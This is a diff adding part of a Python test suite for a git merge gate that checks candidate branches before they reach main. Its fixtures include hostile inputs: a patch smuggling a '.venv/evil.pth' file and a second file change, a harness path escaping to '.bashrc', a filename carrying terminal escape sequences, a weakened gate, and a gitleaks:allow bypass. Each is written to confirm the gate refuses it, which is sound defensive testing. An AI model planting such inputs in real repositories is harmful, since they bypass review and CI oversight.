+    no_after = TOY_VALIDATE.format(marks=marks, breaks="third", body='echo changed').replace(
+        "      - name: after\n        run: echo after >> \"$MARKS/order\"\n", "")
+    worker_branch(lead, env, "task/removed", {"feature-9.txt": "nine\n", ".forgejo/workflows/validate.yml": no_after})
+    calls_before = units()
+    rc, out = integrate(lead, env, "task/removed")
+    nothing_moved(rc, out, "main's parser refuses the candidate's workflows")
+    assert "REMOVED RUN STEP (main runs it, the candidate does not): validate.yml: after" in out and units() == calls_before, out
+    rc, out = integrate(lead, env, "task/removed", "--accept-removed-steps")
+    assert rc == 0, out
+    before = origin_main()
+    assert "removed_step=validate.yml: after" in (stamps / f"{before}.ok").read_text().splitlines()
+    # Moved steps: shown and stamped.
+    head, rest = no_after.split("      - name: environment and clean checkout\n")
+    env_step, third_step = rest.split("      - name: third\n")
+    moved = head + "      - name: third\n" + third_step + "      - name: environment and clean checkout\n" + env_step
+    worker_branch(lead, env, "task/moved", {"feature-8.txt": "eight\n", ".forgejo/workflows/validate.yml": moved})
+    rc, out = integrate(lead, env, "task/moved")
+    assert rc == 0 and "!!! MOVED RUN STEP (another order than main): validate.yml: third" in out, out
+    before = origin_main()
+    assert any(line.startswith("moved_step=validate.yml: third") for line in (stamps / f"{before}.ok").read_text().splitlines())
+    # Added steps: shown and stamped.
+    added = moved.replace("      - name: third\n", "      - name: brand new\n        run: echo new\n      - name: third\n", 1)
+    worker_branch(lead, env, "task/added", {"feature-7.txt": "seven\n", ".forgejo/workflows/validate.yml": added})
+    rc, out = integrate(lead, env, "task/added")
+    assert rc == 0 and "!!! ADDED RUN STEP (the candidate runs it, main does not): validate.yml: brand new" in out, out
+    before = origin_main()
+    assert "added_step=validate.yml: brand new" in (stamps / f"{before}.ok").read_text().splitlines()
+
+    # Stale generated docs: main's harness indexes in the gate; the patch is applied, committed, gated again.
+    worker_branch(lead, env, "task/maps", {"feature-2.txt": "two\n",
+                                           "tools/agent-harness/harness/MARK": "candidate\n"})
+    mode.write_text("maps")
+    calls_before = len(gate_calls(tmp))
+    rc, out = integrate(lead, env, "task/maps")
+    assert rc == 0 and "(attempt 2)" in out, out
+    assert {c[5] for c in gate_calls(tmp)[calls_before:]} == {"main"}, "main's harness, not the candidate's"
+    merged = origin_main()
+    assert git(lead, env, "show", f"{merged}:docs/knowledge-map.md").split() == [
+        "feature-0.txt", "feature-1.txt", "feature-2.txt", "feature-7.txt", "feature-8.txt", "feature-9.txt"]
+    assert len(git(lead, env, "rev-list", "--parents", "-n1", merged).split()) == 3, "still one merge commit"
+    assert re.search(r"^ +docs/knowledge-map.md \| +\d+ \++$", out, re.M), out
+    assert any(re.fullmatch(r"maps_patch=docs/knowledge-map.md \| +\d+ \++", line) for line in
+               (stamps / f"{merged}.ok").read_text().splitlines()), "and recorded in the stamp"
+    assert list(stamps.glob("*.maps.patch")), "the applied patch is kept"
+    before = merged
+    # Anything but a plain modification of a generated file, or the creation of a generated name, is refused; so is
+    # a patch git apply reads differently from the check: a traditional patch smuggled in after a hunk, to a tracked
+    # file or to an ignored path.
+    rename = "diff --git a/docs/home.md b/docs/km.md\nsimilarity index 100%\nrename from docs/home.md\nrename to docs/km.md\n"
+    smuggled = "--- a/shared.txt\n+++ b/shared.txt\n@@ -1 +1 @@\n-one\n+smuggled\n"
+    ignored = "--- /dev/null\n+++ b/.venv/evil.pth\n@@ -0,0 +1 @@\n+import os\n"
+    for kind, extra, needle in (
+            ("maps-mode", None, "not a plain text modification"), ("maps-link", None, "120000"),
+            ("maps-delete", None, "not a plain text modification"), ("maps-new", None, "outside the generated names"),
+            ("maps-other", None, "shared.txt: not a generated file"), ("maps-extra", rename, "unusable header"),
+            ("maps-smuggle", smuggled, "git apply reads other paths in the patch than the check did (docs/knowledge-map.md shared.txt"),
+            ("maps-smuggle", ignored, "git apply reads other paths in the patch than the check did (docs/knowledge-map.md .venv/evil.pth")):
+        name = f"task/{kind}-{len(extra or '')}"
+        worker_branch(lead, env, name, {f"feature-{kind}-{len(extra or '')}.txt": "x\n"})
+        mode.write_text(kind)
+        if extra:
+            (tmp / "extra.patch").write_text(extra)
+        rc, out = integrate(lead, env, name)
+        nothing_moved(rc, out, needle)
+        assert "refused" in out, out
+        (tmp / "extra.patch").unlink(missing_ok=True)
+        for wt in (lead / ".local/integrate").iterdir():
+            assert not (wt / ".venv/evil.pth").exists() and "smuggled" not in (wt / "shared.txt").read_text(), wt
+    mode.write_text("pass")
+
+    # The candidate touches the gate: refused without --accept-gate-change.
+    worker_branch(lead, env, "task/gate", {"scripts/merge-gate.sh": FAKE_GATE.format(gate_id="candidate")})
+    rc, out = integrate(lead, env, "task/gate")
+    nothing_moved(rc, out, "refused: the candidate touches the gate")
+    assert "THE GATE ITSELF CHANGED in this candidate: scripts/merge-gate.sh" in out, out
+    runs_on = TOY_VALIDATE.format(marks=marks, breaks="third", body="echo changed").replace(
+        "runs-on: homelab-iac", "runs-on: another-runner")
+    on_change = TOY_VALIDATE.format(marks=marks, breaks="third", body="echo changed").replace(
+        "branches: [main]", "branches: [main, dev]")
+    job_env = TOY_VALIDATE.format(marks=marks, breaks="third", body="echo changed").replace(
+        "      GREETING: hello\n", "      GREETING: hello\n      MERGE_GATE_NO_LOOPBACK: '1'\n")
+    job_if = TOY_VALIDATE.format(marks=marks, breaks="third", body="echo changed").replace(
+        "    runs-on: homelab-iac\n", "    runs-on: homelab-iac\n    if: false\n")
+    for touched, shown in (({"scripts/install-hooks.sh": "#!/bin/sh\n"}, "scripts/install-hooks.sh"),
+                           ({".githooks/pre-push": "#!/bin/sh\nexit 0\n"}, ".githooks/pre-push"),
+                           ({"scripts/lead-integrate.sh": "#!/bin/sh\n"}, "scripts/lead-integrate.sh"),
+                           ({"Makefile": "install-hooks:\n\ttrue\n"}, "Makefile(install-hooks)"),
+                           ({".forgejo/workflows/deploy.yml": "on: workflow_dispatch\njobs: {}\n"}, "deploy.yml"),
+                           ({".forgejo/workflows/manual.yml": "on: workflow_dispatch\njobs: {}\n"}, "manual.yml(added)"),
+                           ({".forgejo/workflows/validate.yml": runs_on}, "validate.yml(runs-on)"),
+                           ({".forgejo/workflows/validate.yml": on_change}, "validate.yml(on)"),
+                           ({".forgejo/workflows/validate.yml": job_env}, "validate.yml(job validate env)"),
+                           ({".forgejo/workflows/validate.yml": job_if}, "validate.yml(job validate if)"),
+                           ({"tests/new.py": "import os\nos.environ.get('MERGE_GATE_NO_LOOPBACK')\n"},
+                            "MERGE_GATE_NO_LOOPBACK(tests/new.py)"),
+                           ({"harness.yaml": TOY_HARNESS["harness.yaml"] + "verification: {}\n"}, "harness.yaml")):
+        name = "task/touch-" + re.sub(r"[^a-z]", "-", next(iter(touched))) + str(len(shown))
+        worker_branch(lead, env, name, touched)
+        rc, out = integrate(lead, env, name)
+        nothing_moved(rc, out, "refused: the candidate touches the gate")
+        assert shown in out.split("THE GATE ITSELF CHANGED in this candidate: ")[1].splitlines()[0], (shown, out)
+    # Workflows the gate does not run: an unlisted one with any trigger but workflow_dispatch is refused outright.
+    for trigger in ("create", "release", "issue_comment", "pull_request_target"):
+        name = f"task/unlisted-{trigger.replace('_', '-')}"
+        worker_branch(lead, env, name, {f".forgejo/workflows/{trigger}.yml": f"on: {trigger}\njobs: {{}}\n"})
+        rc, out = integrate(lead, env, name, "--accept-gate-change")
+        nothing_moved(rc, out, "may only have workflow_dispatch")
+    # Workflow files Forgejo would read but the gate cannot check: refused outright, before any unit, even accepted.
+    for name, files in (("task/wf-subdir", {".forgejo/workflows/nested/evil.yml": "on: push\njobs: {}\n"}),
+                        ("task/wf-github", {".github/workflows/evil.yml": "on: push\njobs: {}\n"}),
+                        ("task/wf-prefix", {".forgejo/workflows2/evil.yml": "on: push\njobs: {}\n"})):
+        worker_branch(lead, env, name, files)
+        calls_before = units()
+        rc, out = integrate(lead, env, name, "--accept-gate-change")
+        nothing_moved(rc, out, "workflow files Forgejo may read that the gate cannot check")
+        assert units() == calls_before and next(iter(files)) in out, out
+    # An inline gitleaks:allow added by the candidate is a gate change: named, refused without the flag, stamped.
+    worker_branch(lead, env, "task/allow", {"notes.txt": "token = abc  # gitleaks:allow\n"})
+    rc, out = integrate(lead, env, "task/allow")
+    nothing_moved(rc, out, "refused: the candidate touches the gate")
+    assert "!!! the candidate adds gitleaks:allow in: notes.txt" in out, out
+    worker_branch(lead, env, "task/ignore", {".gitleaksignore": "main-ignore-entry\nanother\n"})
+    rc, out = integrate(lead, env, "task/ignore")
+    nothing_moved(rc, out, "THE GATE ITSELF CHANGED in this candidate: .gitleaksignore")
+    rc, out = integrate(lead, env, "task/allow", "--accept-gate-change")
+    assert rc == 0, out
+    before = origin_main()
+    assert "gitleaks_allow=notes.txt" in (stamps / f"{before}.ok").read_text().splitlines()
+    # A test case that skipped itself in the steps unit is counted by the gate and named in the stamp; the stamp
+    # also states the network limit.
+    mode.write_text("skipcase")
+    worker_branch(lead, env, "task/skipcase", {"skipcase.txt": "x\n"})
+    rc, out = integrate(lead, env, "task/skipcase")
+    assert rc == 0, out
+    stamp = (stamps / f"{origin_main()}.ok").read_text().splitlines()
+    assert "skipped_case=7 | SKIPPED test_metrics: no loopback in the merge gate's steps unit (CI runs it)" in stamp, stamp
+    assert f"network_limit={M.EDGE_LIMIT}" in stamp and f"lead-integrate: NOTE {M.EDGE_LIMIT}" in out, out
+    mode.write_text("pass")
+    before = origin_main()
+    # Candidate-derived names reach the terminal and the stamp without their control characters.
+    evil_name = "evil\x1b]0;owned\x07\x1b[2J.yml"
+    worker_branch(lead, env, "task/evil-name", {f".forgejo/workflows/{evil_name}": "on: workflow_dispatch\njobs: {}\n"})
+    rc, out = integrate(lead, env, "task/evil-name")
+    nothing_moved(rc, out, "refused: the candidate touches the gate")
+    assert "evil]0;owned[2J.yml(added)" in out and "\x1b" not in out and "\x07" not in out, repr(out)
+    rc, out = integrate(lead, env, "task/evil-name", "--accept-gate-change")
+    assert rc == 0 and "\x1b" not in out, repr(out)
+    before = origin_main()
+    stamp_text = (stamps / f"{before}.ok").read_text()
+    assert "evil]0;owned[2J.yml(added)" in stamp_text and not re.search(r"[\x00-\x08\x0b-\x1f\x7f]", stamp_text), repr(stamp_text)
+
+    # harness.yaml pointing the harness elsewhere, or gone: named, and refused.
+    escape = TOY_HARNESS["harness.yaml"].replace("docs/knowledge-map.md", "../../../.bashrc")
+    worker_branch(lead, env, "task/harness-escape", {"harness.yaml": escape})
+    rc, out = integrate(lead, env, "task/harness-escape")
+    nothing_moved(rc, out, "refused: the candidate touches the gate")
+    assert "!!! the candidate's harness.yaml changes where the harness reads and writes: paths" in out, out
+    worker_branch(lead, env, "task/harness-gone", {}, remove=("harness.yaml",))
+    rc, out = integrate(lead, env, "task/harness-gone")
+    nothing_moved(rc, out, "harness.yaml (added or removed)")
+    # ... with --accept-gate-change: main's gate, then the candidate's; both pass; both summaries in the stamp.
+    calls_before = len(gate_calls(tmp))
+    rc, out = integrate(lead, env, "task/gate", "--accept-gate-change")
+    assert rc == 0, out
+    assert [c[0] for c in gate_calls(tmp)[calls_before:]] == ["main", "candidate"], gate_calls(tmp)
+    merged = origin_main()
+    stamp = (stamps / f"{merged}.ok").read_text()
+    assert f"summary_candidate_gate=merge-gate: PASS sha={merged} " in stamp and "gate_change=scripts/merge-gate.sh" in stamp
+    before = merged
+    # ... and when the candidate's gate fails, nothing moves even though main's passed.
+    worker_branch(lead, env, "task/gate-fails", {"scripts/merge-gate.sh": "#!/usr/bin/env bash\nexit 1\n"})
+    rc, out = integrate(lead, env, "task/gate-fails", "--accept-gate-change")
+    nothing_moved(rc, out, "the candidate merge gate failed")
+    # ... and a candidate that deletes the gate is refused.
+    worker_branch(lead, env, "task/no-gate", {}, remove=("scripts/merge-gate.sh",))
+    rc, out = integrate(lead, env, "task/no-gate", "--accept-gate-change")
+    nothing_moved(rc, out, "the candidate removes the merge gate")
+
+    # A conflict stops before the gate; the worktree is left for the lead.
+    worker_branch(lead, env, "task/conflict", {"shared.txt": "worker\n"})
+    other = tmp / "other"
+    git(tmp, env, "clone", "-q", str(origin), str(other))
+    (other / "shared.txt").write_text("lead\n")
+    racing = commit_all(other, env, "toy: someone else's change on main")
+    git(other, env, "push", "-q", "--no-verify", "origin", "main")
+    calls = units()
+    rc, out = integrate(lead, env, "task/conflict")
+    assert rc != 0 and "merge conflict" in out, out
+    assert git(lead, env, "rev-parse", "main") == before and origin_main() == racing
+    assert units() == calls, "no gate run after a conflict"
+    left = [p for p in (lead / ".local/integrate").iterdir() if p.name.startswith("task-conflict-")]
+    assert len(left) == 1 and (left[0] / "shared.txt").read_text().startswith("<<<<<<<"), "worktree left for the lead"
+
+
+def check_integration_bootstrap(tmp: Path):
+    """origin/main has no gate yet: refused before any file of the candidate is parsed; with the flag the
+    candidate's gate runs, with a warning, and the stamp says so."""
+    env, origin, lead = setup_integration(tmp, {})
+    marker = tmp / "candidate-parser-ran"
+    parser = STEPS.read_text().replace("\nimport argparse\n", f"\nimport argparse\nopen({str(marker)!r}, 'w').close()\n", 1)
+    worker_branch(lead, env, "task/introduce", fake_gate_files("introduced") | {"scripts/merge-gate-steps.py": parser})
+    rc, out = integrate(lead, env, "task/introduce")
+    assert rc != 0 and "has no merge gate yet (bootstrap)" in out and "--accept-gate-change" in out, out
+    assert not marker.exists(), "the candidate's parser ran before the refusal"
+    assert not (tmp / "systemd-run.argv").exists()
+    drop_worktrees(lead, env)
+    rc, out = integrate(lead, env, "task/introduce", "--accept-gate-change")
+    assert rc == 0, out
+    assert marker.exists() and "WARNING: origin/main has no merge gate yet (bootstrap)" in out, out
+    assert [c[0] for c in gate_calls(tmp)] == ["introduced"], gate_calls(tmp)
+    sha = git(lead, env, "--git-dir", str(origin), "rev-parse", "main")
+    assert "gate=bootstrap" in (lead / f".local/merge-gate/{sha}.ok").read_text()
+
+
+def check_weakened_gate(tmp: Path):
+    """The real gate on main fails a candidate whose own gate was weakened to pass at once."""
+    marks = tmp / "marks"
+    marks.mkdir()
+    env, origin, lead = setup_integration(tmp, toy_gate_files(marks))
+    # The real gate runs with PATH=/usr/bin:/bin; its plan needs an interpreter with PyYAML.
+    env["MERGE_GATE_PYTHON"] = sys.executable
+    start = git(lead, env, "rev-parse", "main")
+    worker_branch(lead, env, "task/weaken", {
+        "scripts/merge-gate.sh": WEAK_GATE,
+        ".forgejo/workflows/validate.yml": TOY_VALIDATE.format(marks=marks, breaks="third", body="exit 3"),
+    })
+    rc, out = integrate(lead, env, "task/weaken")
+    assert rc != 0 and "refused: the candidate touches the gate" in out, out
+    drop_worktrees(lead, env)
+    rc, out = integrate(lead, env, "task/weaken", "--accept-gate-change")
+    assert rc != 0, out
+    assert "THE GATE ITSELF CHANGED in this candidate: scripts/merge-gate.sh" in out, out
+    assert "the main merge gate failed" in out, out
+    assert "merge-gate-steps: !!! CHANGED RUN STEP (same name, other body): validate.yml: third" in out, out
+    assert "merge-gate: FAIL step 5/8 validate.yml: third (exit 3" in out, out
+    assert "weakened-gate-ran" not in (tmp / "gate.calls").read_text(), "the weakened gate never got to vote"
+    assert git(lead, env, "rev-parse", "main") == start
+    assert git(lead, env, "--git-dir", str(origin), "rev-parse", "main") == start
+    assert not list((lead / ".local/merge-gate").glob("*.ok"))
+
+
+def check_tool_verification(tmp: Path):
+    """The real gate through lead-integrate.sh with a tool directory to verify: good passes, tampering fails."""
+    marks = tmp / "marks"
+    marks.mkdir()
+    tools = tmp / "tools"
+    table, payload = make_tool_tree(tools)
+    # main's parser with this tool table and owner (the real one requires root-owned files of the CI pins).
+    parser = STEPS.read_text().replace('\nif __name__ == "__main__":',
+                                       f"\nTOOLS = {table!r}\nTOOL_OWNER_UID = {os.getuid()}\n\nif __name__ == \"__main__\":")
+    env, origin, lead = setup_integration(tmp, toy_gate_files(marks) | {"scripts/merge-gate-steps.py": parser})
+    env.update(MERGE_GATE_PYTHON=sys.executable, MERGE_GATE_TOOLS=str(tools))
+    worker_branch(lead, env, "task/tools", {"feature-1.txt": "one\n", "docs/knowledge-map.md": "feature-0.txt\nfeature-1.txt\n"})
+    rc, out = integrate(lead, env, "task/tools")
+    assert rc == 0 and " tools=verified " in out, out
+    sha = git(lead, env, "rev-parse", "main")
+    assert "tools=unverified" not in (lead / f".local/merge-gate/{sha}.ok").read_text()
+    for label, spoil, restore in (
+            ("tampered", lambda: (tools / "bin/zipped").write_bytes(b"tampered"),
+             lambda: (tools / "bin/zipped").write_bytes(payload["zipped"])),
+            ("group-writable", lambda: (tools / "bin/raw").chmod(0o664), lambda: (tools / "bin/raw").chmod(0o644))):
+        spoil()
+        worker_branch(lead, env, f"task/tools-{label}", {f"feature-{label}.txt": "x\n"})
+        rc, out = integrate(lead, env, f"task/tools-{label}")
+        assert rc != 0 and "do not match the CI pins; nothing was run" in out and "the trusted checks failed" in out, (label, out)
+        assert git(lead, env, "rev-parse", "main") == sha, label
+        restore()
+        drop_worktrees(lead, env)
+        drop_runs(tmp)
+
+
+# ── 5. the pre-push hook ──────────────────────────────────────────────────────────────────────────────────────
+def check_hook(tmp: Path):
+    env = toy_env(tmp)
+    origin = tmp / "hook-origin.git"
+    git(tmp, env, "init", "-q", "--bare", str(origin))
+    repo = tmp / "hook"
+    write_files(repo, {".gitignore": ".local/\n", "a.txt": "a\n"})
+    (repo / ".githooks").mkdir()
+    shutil.copy(HOOK, repo / ".githooks/pre-push")
+    git(repo, env, "init", "-q")
+    git(repo, env, "remote", "add", "origin", str(origin))
+    first = commit_all(repo, env, "toy: a")
+    git(repo, env, "push", "-q", "--no-verify", "origin", "main")
+    git(repo, env, "fetch", "-q", "origin")
+    hooks = repo / ".git/hooks"
+
+    # Installed as a copy of origin/main's hook, mode 0755; a link from the first version is replaced.
+    hooks.mkdir(exist_ok=True)
+    (hooks / "pre-push").symlink_to(repo / ".githooks/pre-push")
+    out = run(["bash", str(INSTALL_HOOKS)], repo, env).stdout
+    assert "origin/main:.githooks/pre-push" in out, out
+    installed = hooks / "pre-push"
+    assert not installed.is_symlink() and installed.stat().st_mode & 0o777 == 0o755
+    assert installed.read_text() == HOOK.read_text()
+    # A later change in the working tree does not change the installed hook.
+    (repo / ".githooks/pre-push").write_text("#!/bin/sh\nexit 0\n")
+    assert installed.read_text() == HOOK.read_text()
+    git(repo, env, "checkout", "-q", "--", ".githooks/pre-push")
+    run(["bash", str(INSTALL_HOOKS)], repo, env)  # idempotent
+    assert git(repo, env, "config", "--get", "core.hooksPath", check=False) == "", "pre-commit hooks keep working"
+    foreign = tmp / "foreign"
+    git(tmp, env, "clone", "-q", str(origin), str(foreign))
+    (foreign / ".git/hooks/pre-push").write_text("#!/bin/sh\necho mine\n")
+    result = run(["bash", str(INSTALL_HOOKS)], foreign, env, check=False)
+    assert result.returncode != 0 and "not the merge-gate hook" in result.stderr, result.stderr
+
+    stamps = repo / ".local/merge-gate"
+    stamps.mkdir(parents=True)
+
+    def push(*extra, bypass=None, cwd=repo):
+        e = dict(env)
+        if bypass is not None:
+            e["MERGE_GATE_BYPASS"] = bypass
+        return run(["git", "push", "origin", *extra], cwd, e, check=False)
+
+    (repo / "b.txt").write_text("b\n")
+    sha = commit_all(repo, env, "toy: b")
+    tree = git(repo, env, "rev-parse", "HEAD^{tree}")
+    result = push("main")
+    assert result.returncode != 0 and "has no merge-gate stamp" in result.stderr, result.stderr
+    assert git(repo, env, "ls-remote", "origin", "refs/heads/main").split()[0] == first
+    assert push("main:refs/heads/topic").returncode == 0, "another branch is not the hook's concern"
+    # A stamp for another tree: refused.
+    (stamps / f"{sha}.ok").write_text(f"sha={sha}\ntree={git(repo, env, 'rev-parse', first + '^{tree}')}\n")
+    result = push("main")
+    assert result.returncode != 0 and "for another tree" in result.stderr, result.stderr
+    # A matching stamp: accepted.
+    (stamps / f"{sha}.ok").write_text(f"sha={sha}\ntree={tree}\ndate=2026-12-04T00:00:00Z\nsummary=merge-gate: PASS\n")
+    result = push("main")
+    assert result.returncode == 0, result.stderr
+    assert git(repo, env, "ls-remote", "origin", "refs/heads/main").split()[0] == sha
+    # Deleting main is refused.
+    result = push(":main")
+    assert result.returncode != 0 and "refusing to delete refs/heads/main" in result.stderr, result.stderr
+    # A push from a worktree: the main checkout's stamps count.
+    wt = tmp / "hook-worktree"
+    git(repo, env, "worktree", "add", "-q", "-b", "wt", str(wt), "main")
+    (wt / "c.txt").write_text("c\n")
+    wsha = commit_all(wt, env, "toy: c from a worktree")
+    result = push("HEAD:main", cwd=wt)
+    assert result.returncode != 0 and "has no merge-gate stamp" in result.stderr, result.stderr
+    (stamps / f"{wsha}.ok").write_text(f"sha={wsha}\ntree={git(wt, env, 'rev-parse', 'HEAD^{tree}')}\n")
+    assert push("HEAD:main", cwd=wt).returncode == 0
+    # The bypass: accepted, printed and logged with its reason.
+    git(repo, env, "merge", "-q", "--ff-only", "wt")
+    (repo / "d.txt").write_text("d\n")
+    unstamped = commit_all(repo, env, "toy: d")
+    assert push("main", bypass="").returncode != 0, "an empty bypass is no bypass"
+    result = push("main", bypass="gate host down, operator approved")
+    assert result.returncode == 0 and "MERGE GATE BYPASSED" in result.stderr, result.stderr
+    log = (stamps / "bypass.log").read_text()
+    assert f"sha={unstamped}" in log and "reason=gate host down, operator approved" in log and "ref=refs/heads/main" in log, log
+
+
+# ── 6. Make's default goal and the documentation ──────────────────────────────────────────────────────────────
+def check_default_goal_and_docs():
+    makefile = (ROOT / "Makefile").read_text()
+    assert ".DEFAULT_GOAL := help" in makefile
+    dry = run(["make", "-n"], ROOT, os.environ).stdout
+    assert dry and all(line.startswith("echo ") for line in dry.splitlines()), dry  # the default goal only prints
+    out = run(["make", "-s"], ROOT, os.environ).stdout
+    for target in ("setup-controller", "install-hooks", "lead-integrate.sh"):
+        assert target in out, target
+    assert run(["make", "-n", "setup-controller"], ROOT, os.environ).stdout.count("venv --clear") == 1
+    assert run(["make", "-n", "install-hooks"], ROOT, os.environ).stdout.strip() == "scripts/install-hooks.sh"
+    readme = (ROOT / "README.md").read_text()
+    assert "make setup-controller" in readme and "requirements-agents.txt" in readme
+    assert "scripts/merge-gate.sh" in (ROOT / "AGENTS.md").read_text()
+    guide = " ".join((ROOT / "docs/guides/engineering-orchestration.md").read_text().split())
+    for needle in ("scripts/lead-integrate.sh", "MERGE_GATE_BYPASS", "claude-gate", "--accept-gate-change",
+                   "--no-verify", "branch protection", "/srv/merge-gate", "systemd-run", "RestrictSUIDSGID=yes",
+                   "harness docs index", "agent-worker.sh configs", "ProtectProc=invisible", "CHECKS-PASS",
+                   "it does not prove a hostile candidate harmless", "MOVED RUN STEP", "at.allow", "bundle create",
+                   "git apply --numstat -z", "an unlisted workflow may only have `workflow_dispatch`",
+                   "PrivateNetwork=yes", "IPAddressDeny=", "What else stays reachable from the steps:",
+                   "address is reachable from the steps unit", "ADDED RUN STEP",
+                   "Running git interactively as the lead inside a worker clone is unsafe", "transfer.fsckObjects=true",
+                   "gitleaks:allow", "**recursively**"):
+        assert needle in guide, needle
+    for script in (GATE, INTEGRATE, HOOK, INSTALL_HOOKS):
+        subprocess.run(["bash", "-n", str(script)], check=True)
+        assert os.access(script, os.X_OK), script
+    assert "set -euo pipefail" in INTEGRATE.read_text()
+
+
+def main():
+    check_real_workflows()
+    check_role()
+    for check in (check_parser, check_tools, check_gate, check_integration, check_integration_bootstrap,
+                  check_weakened_gate, check_tool_verification, check_hook):
+        with tempfile.TemporaryDirectory(prefix="merge-gate-test.") as tmp:
+            check(Path(tmp))
+    check_default_goal_and_docs()
+    print("merge gate: parser, tools, gate, integration, pre-push hook, role and default goal ok")
+
+
+if __name__ == "__main__":
+    main()
